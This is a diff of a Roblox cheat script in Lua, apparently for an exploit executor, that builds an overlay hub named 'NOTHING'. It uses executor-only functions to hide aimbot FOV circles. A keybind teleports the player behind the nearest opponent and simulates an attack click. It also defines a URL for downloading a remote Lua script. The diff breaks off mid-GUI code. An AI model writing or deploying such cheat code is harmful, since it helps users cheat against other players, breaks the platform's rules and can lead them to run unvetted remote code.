@@ -1,616 +1,774 @@
+-- [[ NOTHING — OVERLAY + WELCOME + GAME CARD + FRIENDS ONLINE + MOVABLE "O" LOGO ]]
+
 local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local Lighting = game:GetService("Lighting")
+local CoreGui = game:GetService("CoreGui")
 local RunService = game:GetService("RunService")
+local Stats = game:GetService("Stats")
 local TweenService = game:GetService("TweenService")
 local UserInputService = game:GetService("UserInputService")
+local MarketplaceService = game:GetService("MarketplaceService")
+local VirtualInputManager = pcall(function() return game:GetService("VirtualInputManager") end) and game:GetService("VirtualInputManager") or nil
 
-local LocalPlayer = Players.LocalPlayer
-local Camera = workspace.CurrentCamera
-local playerGui = LocalPlayer:WaitForChild("PlayerGui")
+local HUB_NAME = "NOTHING"
+local LOGO_TEXT = "O"
+local TOGGLE_OVERLAY_KEY = Enum.KeyCode.Z
+local TELEPORT_CLICK_KEY = Enum.KeyCode.R
+local EXTERNAL_URL = "https://api.jnkie.com/api/v1/luascripts/public/8f73c585679d3d6aa7fcc0f3bcac84dc72b1328989eacb2cef66e9b7f34af379/download"
 
-local TOGGLE_KEY = Enum.KeyCode.Z
+local PlayerGui = LocalPlayer:WaitForChild("PlayerGui")
+local OUR_GUI_NAME = "NothingOverlayGui"
 
--- State (Tabless)
-local guiOpen = true
-local espEnabled = false
-local chamsEnabled = false
-local hitboxesEnabled = false
-local tracersEnabled = false
-local teamColorsEnabled = false
-local hideTeamsEnabled = false
+local RComboEnabled = true
+local isRComboRunning = false
+local startClock = os.clock()
 
--- Containers
-local screenGui = Instance.new("ScreenGui")
-screenGui.Name = "NovolineStyleTablessGui"
-screenGui.ResetOnSpawn = false
-screenGui.IgnoreGuiInset = true
-screenGui.Parent = playerGui
+-- ==================== HIDE FOV & EXTERNAL GUIS ====================
+local function HideFovObjectsIn(root)
+	if not root then return end
+	pcall(function()
+		for _, obj in ipairs(root:GetDescendants()) do
+			local ourGui = PlayerGui:FindFirstChild(OUR_GUI_NAME)
+			if obj.Name ~= OUR_GUI_NAME and not (ourGui and obj:IsDescendantOf(ourGui)) then
+				local low = obj.Name:lower()
+				if obj:IsA("ScreenGui") or obj:IsA("BillboardGui") or obj:IsA("SurfaceGui") then
+					if low:find("fov") or low:find("aimbot") then
+						obj.Enabled = false
+					end
+				elseif obj:IsA("GuiObject") then
+					if low:find("fov") or low:find("circle") or low:find("ring") then
+						obj.Visible = false
+					end
+				end
+			end
+		end
+	end)
+end
 
-local tracerLayer = Instance.new("Frame")
-tracerLayer.Name = "TracerLayer"
-tracerLayer.Size = UDim2.fromScale(1, 1)
-tracerLayer.BackgroundTransparency = 1
-tracerLayer.BorderSizePixel = 0
-tracerLayer.Parent = screenGui
+local function HideDrawingFov()
+	pcall(function()
+		if getgc then
+			for _, item in ipairs(getgc(true)) do
+				if type(item) == "table" and rawget(item, "Visible") ~= nil and rawget(item, "Radius") ~= nil then
+					item.Visible = false
+					item.Transparency = 0
+				end
+			end
+		end
+	end)
+end
 
-local espBillboardFolder = Instance.new("Folder")
-espBillboardFolder.Name = "ESPNameTags"
-espBillboardFolder.Parent = playerGui
+task.spawn(function()
+	for _ = 1, 40 do
+		HideFovObjectsIn(PlayerGui)
+		pcall(function() HideFovObjectsIn(CoreGui) end)
+		if gethui then
+			pcall(function() HideFovObjectsIn(gethui()) end)
+		end
+		HideDrawingFov()
+		task.wait(0.25)
+	end
+end)
 
-local hitboxFolder = Instance.new("Folder")
-hitboxFolder.Name = "HitboxBoxes"
-hitboxFolder.Parent = playerGui
+-- ==================== BOOST FPS ====================
+local BoostFpsEnabled = false
+local OrigLighting = {
+	GlobalShadows = Lighting.GlobalShadows,
+	FogEnd = Lighting.FogEnd,
+	EnvironmentDiffuseScale = Lighting.EnvironmentDiffuseScale,
+	EnvironmentSpecularScale = Lighting.EnvironmentSpecularScale,
+}
+local OrigEffects = {}
+local OrigParts = {}
+local AddedConn = nil
 
--- 1. Opening Loading Screen (like video_1)
-local loaderBackdrop = Instance.new("Frame")
-loaderBackdrop.Name = "LoadingScreen"
-loaderBackdrop.Size = UDim2.fromScale(1, 1)
-loaderBackdrop.BackgroundColor3 = Color3.fromRGB(10, 11, 14)
-loaderBackdrop.BackgroundTransparency = 0.25
-loaderBackdrop.BorderSizePixel = 0
-loaderBackdrop.ZIndex = 50
-loaderBackdrop.Parent = screenGui
+local function BoostObj(obj)
+	if not BoostFpsEnabled or not obj then return end
+	if obj:IsA("PostEffect") or obj:IsA("ParticleEmitter") or obj:IsA("Trail") or obj:IsA("Beam") or obj:IsA("Smoke") or obj:IsA("Fire") or obj:IsA("Sparkles") then
+		if OrigEffects[obj] == nil then
+			OrigEffects[obj] = obj.Enabled
+		end
+		obj.Enabled = false
+	elseif obj:IsA("BasePart") then
+		if not OrigParts[obj] then
+			OrigParts[obj] = {
+				CastShadow = obj.CastShadow,
+				Material = obj.Material,
+				Reflectance = obj.Reflectance,
+			}
+		end
+		obj.CastShadow = false
+		obj.Reflectance = 0
+		if obj.Material ~= Enum.Material.Neon and obj.Material ~= Enum.Material.ForceField then
+			obj.Material = Enum.Material.SmoothPlastic
+		end
+	elseif obj:IsA("Decal") or obj:IsA("Texture") then
+		if OrigParts[obj] == nil then
+			OrigParts[obj] = obj.Transparency
+		end
+		obj.Transparency = 1
+	end
+end
 
-local loaderCard = Instance.new("Frame")
-loaderCard.Size = UDim2.new(0, 170, 0, 155)
-loaderCard.AnchorPoint = Vector2.new(0.5, 0.5)
-loaderCard.Position = UDim2.fromScale(0.5, 0.5)
-loaderCard.BackgroundColor3 = Color3.fromRGB(18, 19, 24)
-loaderCard.BorderSizePixel = 0
-loaderCard.ZIndex = 51
-loaderCard.Parent = loaderBackdrop
+local function ToggleBoostFps(state)
+	BoostFpsEnabled = not not state
+	pcall(function()
+		if BoostFpsEnabled then
+			Lighting.GlobalShadows = false
+			Lighting.FogEnd = 9e9
+			Lighting.EnvironmentDiffuseScale = 0
+			Lighting.EnvironmentSpecularScale = 0
 
-local loaderCorner = Instance.new("UICorner")
-loaderCorner.CornerRadius = UDim.new(0, 12)
-loaderCorner.Parent = loaderCard
+			local terrain = workspace:FindFirstChildOfClass("Terrain")
+			if terrain then
+				terrain.WaterWaveSize = 0
+				terrain.WaterWaveSpeed = 0
+				terrain.WaterReflectance = 0
+				terrain.WaterTransparency = 0
+			end
 
-local loaderStroke = Instance.new("UIStroke")
-loaderStroke.Color = Color3.fromRGB(48, 50, 62)
-loaderStroke.Thickness = 1
-loaderStroke.Parent = loaderCard
+			for _, v in ipairs(Lighting:GetDescendants()) do BoostObj(v) end
+			for _, v in ipairs(workspace:GetDescendants()) do BoostObj(v) end
 
-local loaderTitle = Instance.new("TextLabel")
-loaderTitle.Size = UDim2.new(1, 0, 0, 24)
-loaderTitle.Position = UDim2.new(0, 0, 0, 14)
-loaderTitle.BackgroundTransparency = 1
-loaderTitle.Text = "TANJIRO SMOS"
-loaderTitle.TextColor3 = Color3.fromRGB(155, 120, 255)
-loaderTitle.Font = Enum.Font.GothamBold
-loaderTitle.TextSize = 15
-loaderTitle.ZIndex = 52
-loaderTitle.Parent = loaderCard
+			if not AddedConn then
+				AddedConn = workspace.DescendantAdded:Connect(function(v)
+					if BoostFpsEnabled then BoostObj(v) end
+				end)
+			end
+		else
+			if AddedConn then AddedConn:Disconnect(); AddedConn = nil end
+			Lighting.GlobalShadows = OrigLighting.GlobalShadows
+			Lighting.FogEnd = OrigLighting.FogEnd
+			Lighting.EnvironmentDiffuseScale = OrigLighting.EnvironmentDiffuseScale
+			Lighting.EnvironmentSpecularScale = OrigLighting.EnvironmentSpecularScale
 
-local spinnerRing = Instance.new("Frame")
-spinnerRing.Size = UDim2.new(0, 44, 0, 44)
-spinnerRing.AnchorPoint = Vector2.new(0.5, 0.5)
-spinnerRing.Position = UDim2.new(0.5, 0, 0.5, 4)
-spinnerRing.BackgroundColor3 = Color3.fromRGB(30, 32, 42)
-spinnerRing.BorderSizePixel = 0
-spinnerRing.ZIndex = 52
-spinnerRing.Parent = loaderCard
+			for obj, wasOn in pairs(OrigEffects) do
+				if obj and obj.Parent then obj.Enabled = wasOn end
+			end
+			table.clear(OrigEffects)
 
-local spinnerCorner = Instance.new("UICorner")
-spinnerCorner.CornerRadius = UDim.new(1, 0)
-spinnerCorner.Parent = spinnerRing
+			for obj, saved in pairs(OrigParts) do
+				if obj and obj.Parent then
+					if obj:IsA("BasePart") and type(saved) == "table" then
+						obj.CastShadow = saved.CastShadow
+						obj.Material = saved.Material
+						obj.Reflectance = saved.Reflectance
+					elseif (obj:IsA("Decal") or obj:IsA("Texture")) and type(saved) == "number" then
+						obj.Transparency = saved
+					end
+				end
+			end
+			table.clear(OrigParts)
+		end
+	end)
+end
 
-local spinnerStroke = Instance.new("UIStroke")
-spinnerStroke.Color = Color3.fromRGB(165, 130, 255)
-spinnerStroke.Thickness = 3
-spinnerStroke.Parent = spinnerRing
+-- ==================== KEY R TELEPORT + SINGLE FAST LEFT CLICK ====================
+local function GetNearestTargetRoot()
+	local myChar = LocalPlayer.Character
+	local myHrp = myChar and myChar:FindFirstChild("HumanoidRootPart")
+	if not myHrp then return nil end
 
-local spinnerArc = Instance.new("Frame")
-spinnerArc.Size = UDim2.new(0, 10, 0, 10)
-spinnerArc.Position = UDim2.new(0.5, -5, 0, -3)
-spinnerArc.BackgroundColor3 = Color3.fromRGB(220, 200, 255)
-spinnerArc.BorderSizePixel = 0
-spinnerArc.ZIndex = 53
-spinnerArc.Parent = spinnerRing
+	local bestHrp = nil
+	local bestDist = math.huge
 
-local arcCorner = Instance.new("UICorner")
-arcCorner.CornerRadius = UDim.new(1, 0)
-arcCorner.Parent = spinnerArc
-
-local loadingText = Instance.new("TextLabel")
-loadingText.Size = UDim2.new(1, 0, 0, 20)
-loadingText.Position = UDim2.new(0, 0, 1, -30)
-loadingText.BackgroundTransparency = 1
-loadingText.Text = "LOADING SOURCE..."
-loadingText.TextColor3 = Color3.fromRGB(165, 168, 180)
-loadingText.Font = Enum.Font.GothamMedium
-loadingText.TextSize = 11
-loadingText.ZIndex = 52
-loadingText.Parent = loaderCard
-
--- 2. Main Tabless Panel (like video_2)
-local panel = Instance.new("Frame")
-panel.Name = "TablessPanel"
-panel.Size = UDim2.new(0, 260, 0, 325)
-panel.Position = UDim2.new(0.5, -130, 0.5, -162)
-panel.BackgroundColor3 = Color3.fromRGB(22, 23, 27)
-panel.BackgroundTransparency = 0.08
-panel.BorderSizePixel = 0
-panel.Visible = false
-panel.Parent = screenGui
-
-local panelCorner = Instance.new("UICorner")
-panelCorner.CornerRadius = UDim.new(0, 12)
-panelCorner.Parent = panel
-
-local panelStroke = Instance.new("UIStroke")
-panelStroke.Color = Color3.fromRGB(52, 54, 64)
-panelStroke.Thickness = 1
-panelStroke.Parent = panel
-
-local topBar = Instance.new("Frame")
-topBar.Size = UDim2.new(1, 0, 0, 34)
-topBar.BackgroundTransparency = 1
-topBar.Parent = panel
-
-local panelTitle = Instance.new("TextLabel")
-panelTitle.Size = UDim2.new(1, -60, 1, 0)
-panelTitle.Position = UDim2.new(0, 12, 0, 0)
-panelTitle.BackgroundTransparency = 1
-panelTitle.TextXAlignment = Enum.TextXAlignment.Left
-panelTitle.Text = "ESP [Z to Toggle]"
-panelTitle.TextColor3 = Color3.fromRGB(235, 236, 242)
-panelTitle.Font = Enum.Font.GothamBold
-panelTitle.TextSize = 13
-panelTitle.Parent = topBar
-
-local closeBtn = Instance.new("TextButton")
-closeBtn.Size = UDim2.new(0, 24, 0, 24)
-closeBtn.Position = UDim2.new(1, -30, 0, 5)
-closeBtn.BackgroundTransparency = 1
-closeBtn.Text = "×"
-closeBtn.TextColor3 = Color3.fromRGB(170, 173, 185)
-closeBtn.Font = Enum.Font.GothamBold
-closeBtn.TextSize = 16
-closeBtn.Parent = topBar
-
--- Top Dual Feature Cards: ESP & Chams
-local topRow = Instance.new("Frame")
-topRow.Size = UDim2.new(1, -20, 0, 74)
-topRow.Position = UDim2.new(0, 10, 0, 36)
-topRow.BackgroundTransparency = 1
-topRow.Parent = panel
-
-local function makeTopCard(xScale, xOffset, titleStr, subStr, onToggle)
-	local card = Instance.new("Frame")
-	card.Size = UDim2.new(0.5, -5, 1, 0)
-	card.Position = UDim2.new(xScale, xOffset, 0, 0)
-	card.BackgroundColor3 = Color3.fromRGB(32, 33, 39)
-	card.BorderSizePixel = 0
-	card.Parent = topRow
-
-	local cCorner = Instance.new("UICorner")
-	cCorner.CornerRadius = UDim.new(0, 10)
-	cCorner.Parent = card
-
-	local cStroke = Instance.new("UIStroke")
-	cStroke.Color = Color3.fromRGB(56, 58, 68)
-	cStroke.Thickness = 1
-	cStroke.Parent = card
-
-	local iconBox = Instance.new("Frame")
-	iconBox.Size = UDim2.new(0, 28, 0, 28)
-	iconBox.Position = UDim2.new(0, 10, 0, 10)
-	iconBox.BackgroundColor3 = Color3.fromRGB(45, 47, 56)
-	iconBox.BorderSizePixel = 0
-	iconBox.Parent = card
-
-	local iCorner = Instance.new("UICorner")
-	iCorner.CornerRadius = UDim.new(0, 7)
-	iCorner.Parent = iconBox
-
-	local iconLabel = Instance.new("TextLabel")
-	iconLabel.Size = UDim2.fromScale(1, 1)
-	iconLabel.BackgroundTransparency = 1
-	iconLabel.Text = string.sub(titleStr, 1, 1)
-	iconLabel.TextColor3 = Color3.fromRGB(220, 222, 232)
-	iconLabel.Font = Enum.Font.GothamBold
-	iconLabel.TextSize = 13
-	iconLabel.Parent = iconBox
-
-	local lbl = Instance.new("TextLabel")
-	lbl.Size = UDim2.new(1, -16, 0, 16)
-	lbl.Position = UDim2.new(0, 10, 0, 41)
-	lbl.BackgroundTransparency = 1
-	lbl.TextXAlignment = Enum.TextXAlignment.Left
-	lbl.Text = titleStr
-	lbl.TextColor3 = Color3.fromRGB(235, 236, 242)
-	lbl.Font = Enum.Font.GothamBold
-	lbl.TextSize = 12
-	lbl.Parent = card
-
-	local sub = Instance.new("TextLabel")
-	sub.Size = UDim2.new(1, -16, 0, 14)
-	sub.Position = UDim2.new(0, 10, 0, 56)
-	sub.BackgroundTransparency = 1
-	sub.TextXAlignment = Enum.TextXAlignment.Left
-	sub.Text = subStr
-	sub.TextColor3 = Color3.fromRGB(145, 148, 162)
-	sub.Font = Enum.Font.Gotham
-	sub.TextSize = 10
-	sub.Parent = card
-
-	local pill = Instance.new("TextButton")
-	pill.Size = UDim2.new(0, 38, 0, 20)
-	pill.Position = UDim2.new(1, -48, 0, 12)
-	pill.BackgroundColor3 = Color3.fromRGB(52, 54, 64)
-	pill.Text = ""
-	pill.AutoButtonColor = false
-	pill.Parent = card
-
-	local pCorner = Instance.new("UICorner")
-	pCorner.CornerRadius = UDim.new(1, 0)
-	pCorner.Parent = pill
-
-	local knob = Instance.new("Frame")
-	knob.Size = UDim2.new(0, 14, 0, 14)
-	knob.Position = UDim2.new(0, 3, 0.5, -7)
-	knob.BackgroundColor3 = Color3.fromRGB(220, 222, 232)
-	knob.BorderSizePixel = 0
-	knob.Parent = pill
-
-	local kCorner = Instance.new("UICorner")
-	kCorner.CornerRadius = UDim.new(1, 0)
-	kCorner.Parent = knob
-
-	local active = false
-	local function setState(state)
-		active = state
-		pill.BackgroundColor3 = active and Color3.fromRGB(152, 118, 255) or Color3.fromRGB(52, 54, 64)
-		knob.Position = active and UDim2.new(1, -17, 0.5, -7) or UDim2.new(0, 3, 0.5, -7)
-		knob.BackgroundColor3 = active and Color3.fromRGB(25, 22, 38) or Color3.fromRGB(220, 222, 232)
-		onToggle(active)
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= LocalPlayer and plr.Character then
+			local hum = plr.Character:FindFirstChildOfClass("Humanoid")
+			local hrp = plr.Character:FindFirstChild("HumanoidRootPart")
+			if hum and hum.Health > 0 and hrp then
+				local d = (hrp.Position - myHrp.Position).Magnitude
+				if d < bestDist then
+					bestDist = d
+					bestHrp = hrp
+				end
+			end
+		end
 	end
 
-	pill.MouseButton1Click:Connect(function()
-		setState(not active)
-	end)
-
-	return setState
+	return bestHrp
 end
 
-local setEspState = makeTopCard(0, 0, "ESP", "Names & tags", function(v)
-	espEnabled = v
-end)
+local function FireSingleLeftClick()
+	local char = LocalPlayer.Character
+	local tool = char and char:FindFirstChildOfClass("Tool")
 
-local setChamsState = makeTopCard(0.5, 5, "Chams", "Highlight", function(v)
-	chamsEnabled = v
-end)
+	pcall(function()
+		if tool then
+			tool:Activate()
+		end
+	end)
 
--- Lower List Card: Hitboxes, Team colors, Tracers, Hide teams
-local listCard = Instance.new("Frame")
-listCard.Size = UDim2.new(1, -20, 0, 198)
-listCard.Position = UDim2.new(0, 10, 0, 118)
-listCard.BackgroundColor3 = Color3.fromRGB(32, 33, 39)
-listCard.BorderSizePixel = 0
-listCard.Parent = panel
-
-local listCorner = Instance.new("UICorner")
-listCorner.CornerRadius = UDim.new(0, 10)
-listCorner.Parent = listCard
-
-local listStroke = Instance.new("UIStroke")
-listStroke.Color = Color3.fromRGB(56, 58, 68)
-listStroke.Thickness = 1
-listStroke.Parent = listCard
-
-local function makeSwitchRow(yPos, titleStr, subStr, onToggle)
-	local row = Instance.new("Frame")
-	row.Size = UDim2.new(1, 0, 0, 48)
-	row.Position = UDim2.new(0, 0, 0, yPos)
-	row.BackgroundTransparency = 1
-	row.Parent = listCard
-
-	local lbl = Instance.new("TextLabel")
-	lbl.Size = UDim2.new(1, -68, 0, 18)
-	lbl.Position = UDim2.new(0, 12, 0, 6)
-	lbl.BackgroundTransparency = 1
-	lbl.TextXAlignment = Enum.TextXAlignment.Left
-	lbl.Text = titleStr
-	lbl.TextColor3 = Color3.fromRGB(235, 236, 242)
-	lbl.Font = Enum.Font.GothamMedium
-	lbl.TextSize = 12
-	lbl.Parent = row
-
-	local sub = Instance.new("TextLabel")
-	sub.Size = UDim2.new(1, -68, 0, 15)
-	sub.Position = UDim2.new(0, 12, 0, 24)
-	sub.BackgroundTransparency = 1
-	sub.TextXAlignment = Enum.TextXAlignment.Left
-	sub.Text = subStr
-	sub.TextColor3 = Color3.fromRGB(140, 143, 156)
-	sub.Font = Enum.Font.Gotham
-	sub.TextSize = 10
-	sub.Parent = row
-
-	local pill = Instance.new("TextButton")
-	pill.Size = UDim2.new(0, 38, 0, 20)
-	pill.Position = UDim2.new(1, -50, 0.5, -10)
-	pill.BackgroundColor3 = Color3.fromRGB(52, 54, 64)
-	pill.Text = ""
-	pill.AutoButtonColor = false
-	pill.Parent = row
-
-	local pCorner = Instance.new("UICorner")
-	pCorner.CornerRadius = UDim.new(1, 0)
-	pCorner.Parent = pill
-
-	local knob = Instance.new("Frame")
-	knob.Size = UDim2.new(0, 14, 0, 14)
-	knob.Position = UDim2.new(0, 3, 0.5, -7)
-	knob.BackgroundColor3 = Color3.fromRGB(220, 222, 232)
-	knob.BorderSizePixel = 0
-	knob.Parent = pill
-
-	local kCorner = Instance.new("UICorner")
-	kCorner.CornerRadius = UDim.new(1, 0)
-	kCorner.Parent = knob
-
-	local active = false
-	pill.MouseButton1Click:Connect(function()
-		active = not active
-		pill.BackgroundColor3 = active and Color3.fromRGB(152, 118, 255) or Color3.fromRGB(52, 54, 64)
-		knob.Position = active and UDim2.new(1, -17, 0.5, -7) or UDim2.new(0, 3, 0.5, -7)
-		knob.BackgroundColor3 = active and Color3.fromRGB(25, 22, 38) or Color3.fromRGB(220, 222, 232)
-		onToggle(active)
+	pcall(function()
+		if mouse1press and mouse1release then
+			mouse1press()
+			task.wait(0.015)
+			mouse1release()
+		elseif VirtualInputManager then
+			local cam = workspace.CurrentCamera
+			local vp = cam and cam.ViewportSize or Vector2.new(1280, 720)
+			VirtualInputManager:SendMouseButtonEvent(vp.X * 0.5, vp.Y * 0.5, 0, true, game, 1)
+			task.wait(0.015)
+			VirtualInputManager:SendMouseButtonEvent(vp.X * 0.5, vp.Y * 0.5, 0, false, game, 1)
+		end
 	end)
 end
 
-makeSwitchRow(2, "Hitboxes", "Show player bounds", function(v)
-	hitboxesEnabled = v
+local function TriggerTeleportAndSingleClick()
+	if not RComboEnabled or isRComboRunning then return end
+	isRComboRunning = true
+
+	task.spawn(function()
+		pcall(function()
+			local char = LocalPlayer.Character
+			local hrp = char and char:FindFirstChild("HumanoidRootPart")
+			local targetHrp = GetNearestTargetRoot()
+
+			if hrp and targetHrp then
+				local behindPos = targetHrp.Position - (targetHrp.CFrame.LookVector * 3.2)
+				local lookTarget = Vector3.new(targetHrp.Position.X, behindPos.Y, targetHrp.Position.Z)
+				hrp.AssemblyLinearVelocity = Vector3.zero
+				hrp.AssemblyAngularVelocity = Vector3.zero
+				hrp.CFrame = CFrame.lookAt(behindPos, lookTarget)
+			elseif hrp then
+				local mouse = LocalPlayer:GetMouse()
+				if mouse and mouse.Hit then
+					local hitPos = mouse.Hit.Position
+					local dest = Vector3.new(hitPos.X, hrp.Position.Y, hitPos.Z)
+					hrp.AssemblyLinearVelocity = Vector3.zero
+					hrp.CFrame = CFrame.new(dest + Vector3.new(0, 0.5, 0)) * hrp.CFrame.Rotation
+				end
+			end
+
+			FireSingleLeftClick()
+		end)
+		isRComboRunning = false
+	end)
+end
+
+-- ==================== GUI BUILD ====================
+local oldGui = PlayerGui:FindFirstChild(OUR_GUI_NAME)
+if oldGui then oldGui:Destroy() end
+
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = OUR_GUI_NAME
+ScreenGui.ResetOnSpawn = false
+ScreenGui.IgnoreGuiInset = true
+ScreenGui.DisplayOrder = 999999
+ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+ScreenGui.Parent = PlayerGui
+
+local C_PANEL = Color3.fromRGB(16, 16, 19)
+local C_CARD  = Color3.fromRGB(22, 22, 26)
+local C_CHIP  = Color3.fromRGB(34, 34, 40)
+local C_TXT   = Color3.fromRGB(245, 245, 248)
+local C_MUTED = Color3.fromRGB(155, 155, 166)
+
+local function StyleCard(frame, radius, alpha, strokeAlpha)
+	frame.BackgroundColor3 = C_CARD
+	frame.BackgroundTransparency = alpha or 0.14
+	frame.BorderSizePixel = 0
+	Instance.new("UICorner", frame).CornerRadius = UDim.new(0, radius or 14)
+	local st = Instance.new("UIStroke", frame)
+	st.Color = Color3.fromRGB(255, 255, 255)
+	st.Transparency = strokeAlpha or 0.88
+	st.Thickness = 1
+	return st
+end
+
+-- Movable "O" Logo Card (always accessible & smooth drag)
+local LogoCard = Instance.new("Frame")
+LogoCard.Name = "LogoCard"
+LogoCard.Size = UDim2.new(0, 84, 0, 84)
+LogoCard.Position = UDim2.new(0, 24, 0.5, -42)
+LogoCard.ClipsDescendants = true
+LogoCard.Active = true
+LogoCard.Visible = true
+LogoCard.ZIndex = 20
+LogoCard.Parent = ScreenGui
+StyleCard(LogoCard, 42, 0.14, 0.78)
+
+local LogoLabel = Instance.new("TextLabel")
+LogoLabel.Name = "LogoLabel"
+LogoLabel.Size = UDim2.new(1, 0, 1, 0)
+LogoLabel.BackgroundTransparency = 1
+LogoLabel.Text = LOGO_TEXT
+LogoLabel.TextColor3 = C_TXT
+LogoLabel.Font = Enum.Font.GothamBlack
+LogoLabel.TextSize = 48
+LogoLabel.ZIndex = 21
+LogoLabel.Parent = LogoCard
+
+-- Overlay Container (toggles on Z)
+local OverlayRoot = Instance.new("Frame")
+OverlayRoot.Name = "OverlayRoot"
+OverlayRoot.Size = UDim2.new(1, 0, 1, 0)
+OverlayRoot.BackgroundColor3 = C_PANEL
+OverlayRoot.BackgroundTransparency = 0.42
+OverlayRoot.BorderSizePixel = 0
+OverlayRoot.Visible = false
+OverlayRoot.ZIndex = 10
+OverlayRoot.Parent = ScreenGui
+
+-- Top-Left: Welcome back, <PlayerName> + tag
+local TopLeftBox = Instance.new("Frame")
+TopLeftBox.Size = UDim2.new(0, 340, 0, 74)
+TopLeftBox.Position = UDim2.new(0, 24, 0, 20)
+TopLeftBox.BackgroundTransparency = 1
+TopLeftBox.ZIndex = 12
+TopLeftBox.Parent = OverlayRoot
+
+local WelcomeLabel = Instance.new("TextLabel")
+WelcomeLabel.Size = UDim2.new(1, 0, 0, 30)
+WelcomeLabel.Position = UDim2.new(0, 0, 0, 0)
+WelcomeLabel.BackgroundTransparency = 1
+WelcomeLabel.Text = "Welcome back, " .. LocalPlayer.Name
+WelcomeLabel.TextColor3 = C_TXT
+WelcomeLabel.Font = Enum.Font.GothamBold
+WelcomeLabel.TextSize = 24
+WelcomeLabel.TextXAlignment = Enum.TextXAlignment.Left
+WelcomeLabel.ZIndex = 12
+WelcomeLabel.Parent = TopLeftBox
+
+local SubWelcome = Instance.new("TextLabel")
+SubWelcome.Size = UDim2.new(1, 0, 0, 16)
+SubWelcome.Position = UDim2.new(0, 0, 0, 30)
+SubWelcome.BackgroundTransparency = 1
+SubWelcome.Text = "Press Z to close  •  Press R for TP + 1 Click"
+SubWelcome.TextColor3 = C_MUTED
+SubWelcome.Font = Enum.Font.GothamMedium
+SubWelcome.TextSize = 12
+SubWelcome.TextXAlignment = Enum.TextXAlignment.Left
+SubWelcome.ZIndex = 12
+SubWelcome.Parent = TopLeftBox
+
+local TagPill = Instance.new("Frame")
+TagPill.Size = UDim2.new(0, 118, 0, 22)
+TagPill.Position = UDim2.new(0, 0, 0, 50)
+TagPill.BackgroundColor3 = Color3.fromRGB(45, 24, 28)
+TagPill.BackgroundTransparency = 0.2
+TagPill.BorderSizePixel = 0
+TagPill.ZIndex = 12
+TagPill.Parent = TopLeftBox
+Instance.new("UICorner", TagPill).CornerRadius = UDim.new(0, 6)
+
+local TagText = Instance.new("TextLabel")
+TagText.Size = UDim2.new(1, -10, 1, 0)
+TagText.Position = UDim2.new(0, 5, 0, 0)
+TagText.BackgroundTransparency = 1
+TagText.Text = HUB_NAME .. "  •  LIVE"
+TagText.TextColor3 = Color3.fromRGB(245, 110, 120)
+TagText.Font = Enum.Font.GothamBold
+TagText.TextSize = 10
+TagText.TextXAlignment = Enum.TextXAlignment.Left
+TagText.ZIndex = 13
+TagText.Parent = TagPill
+
+-- Top-Right: Clock pill
+local ClockPill = Instance.new("Frame")
+ClockPill.Size = UDim2.new(0, 130, 0, 30)
+ClockPill.Position = UDim2.new(1, -154, 0, 20)
+ClockPill.ZIndex = 12
+ClockPill.Parent = OverlayRoot
+StyleCard(ClockPill, 15, 0.18, 0.85)
+
+local ClockText = Instance.new("TextLabel")
+ClockText.Size = UDim2.new(1, -14, 1, 0)
+ClockText.Position = UDim2.new(0, 7, 0, 0)
+ClockText.BackgroundTransparency = 1
+ClockText.Text = os.date("%H:%M  %a %d")
+ClockText.TextColor3 = C_TXT
+ClockText.Font = Enum.Font.GothamBold
+ClockText.TextSize = 11
+ClockText.ZIndex = 13
+ClockText.Parent = ClockPill
+
+-- Bottom-Right: Current Game Card + Server Stats + Friends Online
+local GameCard = Instance.new("Frame")
+GameCard.Name = "CurrentGameCard"
+GameCard.Size = UDim2.new(0, 232, 0, 152)
+GameCard.Position = UDim2.new(1, -256, 1, -334)
+GameCard.ZIndex = 12
+GameCard.Parent = OverlayRoot
+StyleCard(GameCard, 14, 0.14, 0.86)
+
+local GameThumb = Instance.new("ImageLabel")
+GameThumb.Size = UDim2.new(0, 54, 0, 54)
+GameThumb.Position = UDim2.new(0, 12, 0, 12)
+GameThumb.BackgroundColor3 = C_CHIP
+GameThumb.BorderSizePixel = 0
+GameThumb.Image = "rbxassetid://7072718362"
+GameThumb.ScaleType = Enum.ScaleType.Crop
+GameThumb.ZIndex = 13
+GameThumb.Parent = GameCard
+Instance.new("UICorner", GameThumb).CornerRadius = UDim.new(0, 10)
+
+local GameTitleLabel = Instance.new("TextLabel")
+GameTitleLabel.Size = UDim2.new(1, -82, 0, 22)
+GameTitleLabel.Position = UDim2.new(0, 74, 0, 12)
+GameTitleLabel.BackgroundTransparency = 1
+GameTitleLabel.Text = "Loading Game..."
+GameTitleLabel.TextColor3 = C_TXT
+GameTitleLabel.Font = Enum.Font.GothamBold
+GameTitleLabel.TextSize = 13
+GameTitleLabel.TextTruncate = Enum.TextTruncate.AtEnd
+GameTitleLabel.TextXAlignment = Enum.TextXAlignment.Left
+GameTitleLabel.ZIndex = 13
+GameTitleLabel.Parent = GameCard
+
+local GameCreatorLabel = Instance.new("TextLabel")
+GameCreatorLabel.Size = UDim2.new(1, -82, 0, 16)
+GameCreatorLabel.Position = UDim2.new(0, 74, 0, 34)
+GameCreatorLabel.BackgroundTransparency = 1
+GameCreatorLabel.Text = "Place " .. tostring(game.PlaceId)
+GameCreatorLabel.TextColor3 = C_MUTED
+GameCreatorLabel.Font = Enum.Font.GothamMedium
+GameCreatorLabel.TextSize = 10
+GameCreatorLabel.TextTruncate = Enum.TextTruncate.AtEnd
+GameCreatorLabel.TextXAlignment = Enum.TextXAlignment.Left
+GameCreatorLabel.ZIndex = 13
+GameCreatorLabel.Parent = GameCard
+
+local GameSubLabel = Instance.new("TextLabel")
+GameSubLabel.Size = UDim2.new(1, -24, 0, 16)
+GameSubLabel.Position = UDim2.new(0, 12, 0, 74)
+GameSubLabel.BackgroundTransparency = 1
+GameSubLabel.Text = "Job: " .. (game.JobId ~= "" and string.sub(game.JobId, 1, 12) or "Studio")
+GameSubLabel.TextColor3 = C_MUTED
+GameSubLabel.Font = Enum.Font.GothamMedium
+GameSubLabel.TextSize = 10
+GameSubLabel.TextXAlignment = Enum.TextXAlignment.Left
+GameSubLabel.ZIndex = 13
+GameSubLabel.Parent = GameCard
+
+local RejoinBtn = Instance.new("TextButton")
+RejoinBtn.Size = UDim2.new(1, -24, 0, 28)
+RejoinBtn.Position = UDim2.new(0, 12, 1, -40)
+RejoinBtn.BackgroundColor3 = C_CHIP
+RejoinBtn.Text = "Rejoin Server"
